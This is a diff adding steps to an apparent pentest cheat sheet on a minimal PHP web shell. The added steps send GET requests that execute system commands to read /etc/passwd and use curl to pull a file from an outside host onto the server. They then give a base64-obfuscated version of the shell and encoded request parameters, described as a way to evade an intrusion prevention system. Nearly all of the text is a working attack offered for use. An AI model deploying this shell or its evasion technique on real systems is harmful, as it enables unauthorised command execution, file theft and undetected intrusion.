@@ -51,3 +51,37 @@ Close and save
 `$_($__);`
 
 `?>`
+
+- Send GET request
+
+`http://target-ip/test.php?_=system&__=(cat%20/etc/passwd)`
+
+- Use same script to download a file to the web server
+
+`http://target-ip/test.php?_=system&__=curl%20http://www.weathergraphics.com/nws/sample/050830xx_nws_now.txt`
+
+**Obfuscating passed params to evade IPS**
+
+- Edit same file
+
+`<?php`
+
+`$_ = $_GET['_'];`
+
+`$__ = $_GET['__'];`
+
+`$_ = base64_decode($_);`
+
+`$__ = base64_decode($__);`
+
+`$_($__);`
+
+`?>`
+
+- Send GET request with encoded params
+
+`http://target-ip/test.php?_=c3lzdGVt&__=Y2F0IC9ldGMvcGFzc3dk`
+
+c3lzdGVt = system
+
+Y2F0IC9ldGMvcGFzc3dk = (cat /etc/passwd)
